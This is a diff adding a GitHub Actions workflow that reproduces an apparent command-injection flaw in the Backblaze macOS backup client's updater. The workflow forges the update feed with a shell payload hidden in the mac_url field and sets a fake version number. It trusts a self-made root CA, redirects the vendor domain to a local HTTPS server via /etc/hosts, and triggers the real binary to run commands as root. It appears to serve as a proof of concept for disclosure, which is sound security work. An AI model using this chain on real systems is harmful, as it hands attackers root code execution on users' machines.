@@ -1,0 +1,206 @@
+name: issue5-macos-attacker
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  attacker:
+    runs-on: macos-15-intel
+    timeout-minutes: 25
+    steps:
+      - name: Diagnostics
+        run: |
+          sw_vers
+          uname -a
+          id
+          sudo -n id
+          cat /etc/hosts
+          ls -la /etc/ssl 2>&1 | head -20 || true
+          /usr/bin/openssl version 2>&1 || true
+
+      - name: Stage genuine 10.0.4.1082 payload (no cache feed written)
+        run: |
+          set -euo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          rm -rf "$WORK"
+          mkdir -p "$WORK/pkg" "$WORK/work"
+          cd "$WORK"
+          curl -fL --retry 3 -o bzinstall-mac-10.0.4.1082.zip "https://ca000.backblaze.com/api/install_backblaze?file=bzinstall-mac-10.0.4.1082.zip"
+          shasum -a 256 bzinstall-mac-10.0.4.1082.zip | tee zip.sha256
+          unzip -q -o bzinstall-mac-10.0.4.1082.zip -d pkg
+          pkgutil --expand-full "pkg/bzdoinstall.app/Contents/Resources/modernPayload.pkg" "$WORK/expanded"
+          BZT="$(find "$WORK/expanded" -type f -name bztransmit | head -1)"
+          echo "BZT=$BZT"
+          shasum -a 256 "$BZT"
+          PAYLOAD="$(find "$WORK/expanded" -type d -name Payload | head -1)"
+          echo "PAYLOAD=$PAYLOAD"
+          sudo ditto "$PAYLOAD" /
+          sudo mkdir -p /Library/Backblaze.bzpkg/bzdata/bzupdates \
+            /Library/Backblaze.bzpkg/bzdata/bzfilelists \
+            /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit \
+            /Library/Backblaze.bzpkg/bzdata/bzbackup/bzdatacenter/bz_sent \
+            /Library/Backblaze.bzpkg/bzdata/bzbackup/bzdatacenter/bz_received \
+            /Library/Backblaze.bzpkg/bzdata/bzrestore \
+            /Library/Backblaze.bzpkg/bzupdates
+          sudo cp "$BZT" /Library/Backblaze.bzpkg/bztransmit
+          sudo chmod 755 /Library/Backblaze.bzpkg/bztransmit
+          sudo rm -f /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml
+          sudo xattr -dr com.apple.quarantine /Library/Backblaze.bzpkg 2>/dev/null || true
+          echo "--- staged bztransmit ---"
+          shasum -a 256 /Library/Backblaze.bzpkg/bztransmit
+          echo "--- bzdata perms ---"
+          stat -f '%Sp %Su %Sg %N' /Library/Backblaze.bzpkg/bzdata /Library/Backblaze.bzpkg/bzdata/bzupdates /Library/Backblaze.bzpkg/bzupdates 2>&1 || true
+
+      - name: Attacker route - local trusted HTTPS feed via /etc/hosts + fetchclientversionxml
+        run: |
+          set -uo pipefail
+          WORK="$RUNNER_TEMP/issue5"
+          cd "$WORK"
+
+          echo "=== 1. fetch live feed before hosts change ==="
+          curl -sS -o live-clientversion.xml "https://ca000.backblaze.com/api/clientversion.xml"
+          shasum -a 256 live-clientversion.xml | tee live.sha256
+
+          python3 - <<'PY'
+          import pathlib, re
+          s = pathlib.Path("live-clientversion.xml").read_text()
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_version=")[^"]*(")', r'\g<1>99.0.0.1\g<2>', s, count=1)
+          payload_attr = '%B2_HOST%/macos/computerbackup/bzinstall-mac-9.2.2.898.zip?file=x#$(cd${IFS}..;id&gt;bzproof;cd${IFS}bzupdates;ln${IFS}-s${IFS}*.zip${IFS}x#o.zip;echo${IFS}o).zip'
+          s2 = re.sub(r'(<autoupdate[^>]*\bmac_url=")[^"]*(")', lambda m: m.group(1) + payload_attr + m.group(2), s2, count=1)
+          pathlib.Path("forged-clientversion.xml").write_text(s2)
+          assert 'mac_version="99.0.0.1"' in s2
+          assert payload_attr in s2
+          print("forged feed written")
+          PY
+          shasum -a 256 forged-clientversion.xml | tee forged.sha256
+
+          echo "=== 2. create local CA + server cert for ca000.backblaze.com ==="
+          mkdir -p pki mnt/api
+          cat > pki/ca.cnf <<'EOF'
+          [req]
+          distinguished_name = dn
+          prompt = no
+          x509_extensions = v3_ca
+          [dn]
+          CN = Issue5 Test Root CA
+          [v3_ca]
+          basicConstraints = critical,CA:TRUE
+          keyUsage = critical,keyCertSign,cRLSign
+          EOF
+          cat > pki/srv.cnf <<'EOF'
+          [req]
+          distinguished_name = dn
+          prompt = no
+          [dn]
+          CN = ca000.backblaze.com
+          [v3_req]
+          basicConstraints = CA:FALSE
+          keyUsage = digitalSignature,keyEncipherment
+          extendedKeyUsage = serverAuth
+          subjectAltName = DNS:ca000.backblaze.com
+          EOF
+          openssl req -x509 -newkey rsa:2048 -nodes -days 2 -keyout pki/ca.key -out pki/ca.crt -config pki/ca.cnf -extensions v3_ca
+          openssl req -newkey rsa:2048 -nodes -keyout pki/srv.key -out pki/srv.csr -config pki/srv.cnf
+          openssl x509 -req -in pki/srv.csr -CA pki/ca.crt -CAkey pki/ca.key -CAcreateserial -days 2 -out pki/srv.crt -extfile pki/srv.cnf -extensions v3_req
+          openssl x509 -in pki/srv.crt -noout -subject -issuer -ext subjectAltName || true
+
+          echo "=== 3. trust CA: System keychain + OpenSSL bundle ==="
+          sudo security add-trusted-cert -d -r trustRoot -k /Library/Keychains/System.keychain pki/ca.crt
+          security find-certificate -a -c "Issue5 Test Root CA" /Library/Keychains/System.keychain | head -10 || true
+          ls -la /etc/ssl/cert.pem 2>&1 || true
+          if [ -f /etc/ssl/cert.pem ]; then
+            sudo cp /etc/ssl/cert.pem /etc/ssl/cert.pem.before-issue5
+            sudo sh -c "cat pki/ca.crt >> /etc/ssl/cert.pem"
+          else
+            sudo mkdir -p /etc/ssl
+            sudo cp pki/ca.crt /etc/ssl/cert.pem
+          fi
+          echo "bundle tail check:"; tail -3 /etc/ssl/cert.pem 2>&1 || true
+
+          echo "=== 4. start local HTTPS server on 127.0.0.1:443 ==="
+          cp forged-clientversion.xml mnt/api/clientversion.xml
+          cat > server.py <<'PY'
+          import http.server, ssl, os
+          base = os.path.dirname(os.path.abspath(__file__))
+          os.chdir(os.path.join(base, "mnt"))
+          httpd = http.server.ThreadingHTTPServer(("127.0.0.1", 443), http.server.SimpleHTTPRequestHandler)
+          ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
+          ctx.load_cert_chain(os.path.join(base, "pki/srv.crt"), os.path.join(base, "pki/srv.key"))
+          httpd.socket = ctx.wrap_socket(httpd.socket, server_side=True)
+          httpd.serve_forever()
+          PY
+          sudo python3 server.py > server.log 2>&1 &
+          SRVPID=$!
+          echo "server pid=$SRVPID"
+
+          echo "=== 5. /etc/hosts mapping + flush DNS ==="
+          echo "127.0.0.1 ca000.backblaze.com" | sudo tee -a /etc/hosts
+          sudo dscacheutil -flushcache || true
+          sudo killall -HUP mDNSResponder || true
+          sleep 1
+          dscacheutil -q host -a name ca000.backblaze.com | head -10 || true
+
+          echo "=== 6. curl via local HTTPS ==="
+          curl -sS -v --max-time 15 -o curl-clientversion.xml "https://ca000.backblaze.com/api/clientversion.xml" > curl-v.txt 2>&1
+          echo "curl rc=$?"
+          tail -18 curl-v.txt
+          shasum -a 256 curl-clientversion.xml || true
+          cmp -s curl-clientversion.xml forged-clientversion.xml && echo "CURL_MATCH=YES" || echo "CURL_MATCH=NO"
+
+          echo "=== 7. real bztransmit -fetchclientversionxml ==="
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -fetchclientversionxml > fetch.log 2>&1
+          echo "fetch rc=$?"
+          cat fetch.log
+          echo "--- cache after fetch ---"
+          sudo ls -la /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+          sudo shasum -a 256 /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml 2>&1 || true
+          sudo cmp -s /Library/Backblaze.bzpkg/bzdata/bzupdates/clientversion.xml forged-clientversion.xml && echo "CACHE_MATCH=YES" || echo "CACHE_MATCH=NO"
+          echo "--- server log after fetch ---"
+          cat server.log
+
+          echo "=== 8. real bztransmit -downloadautoupdateifappropriate ==="
+          cd "$WORK/work"
+          sudo -n /Library/Backblaze.bzpkg/bztransmit -downloadautoupdateifappropriate > trigger.log 2>&1
+          echo "trigger rc=$?"
+          cat trigger.log
+          echo "--- marker ---"
+          sudo find /Library/Backblaze.bzpkg -maxdepth 3 -name 'bzproof*' -ls 2>/dev/null || true
+          if [ -f /Library/Backblaze.bzpkg/bzproof ]; then
+            sudo stat -f 'uid=%u gid=%g size=%z mode=%Sp' /Library/Backblaze.bzpkg/bzproof | tee marker_stat.txt
+            sudo cat /Library/Backblaze.bzpkg/bzproof | tee marker_content.txt
+            sudo shasum -a 256 /Library/Backblaze.bzpkg/bzproof | tee marker_sha256.txt
+            sudo cp /Library/Backblaze.bzpkg/bzproof "$WORK/bzproof_copy"
+          fi
+          echo "--- bztransmit logs ---"
+          sudo sh -c 'for f in /Library/Backblaze.bzpkg/bzdata/bzlogs/bztransmit/*.log; do echo "=== $f"; cat "$f"; done' > "$WORK/bztransmit_logs.txt" 2>&1 || true
+          tail -240 "$WORK/bztransmit_logs.txt"
+          echo "--- server log final ---"
+          cat server.log
+          sudo pkill -f "$WORK/server.py" 2>/dev/null || kill "$SRVPID" 2>/dev/null || true
+
+      - name: Upload artifacts
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: issue5-macos-attacker-evidence
+          path: |
+            ${{ runner.temp }}/issue5/zip.sha256
+            ${{ runner.temp }}/issue5/live.sha256
+            ${{ runner.temp }}/issue5/forged.sha256
+            ${{ runner.temp }}/issue5/live-clientversion.xml
+            ${{ runner.temp }}/issue5/forged-clientversion.xml
+            ${{ runner.temp }}/issue5/curl-clientversion.xml
+            ${{ runner.temp }}/issue5/curl-v.txt
+            ${{ runner.temp }}/issue5/fetch.log
+            ${{ runner.temp }}/issue5/trigger.log
+            ${{ runner.temp }}/issue5/server.log
+            ${{ runner.temp }}/issue5/bztransmit_logs.txt
+            ${{ runner.temp }}/issue5/marker_stat.txt
+            ${{ runner.temp }}/issue5/marker_content.txt
+            ${{ runner.temp }}/issue5/marker_sha256.txt
+            ${{ runner.temp }}/issue5/bzproof_copy
+            ${{ runner.temp }}/issue5/pki/ca.crt
+            ${{ runner.temp }}/issue5/pki/srv.crt
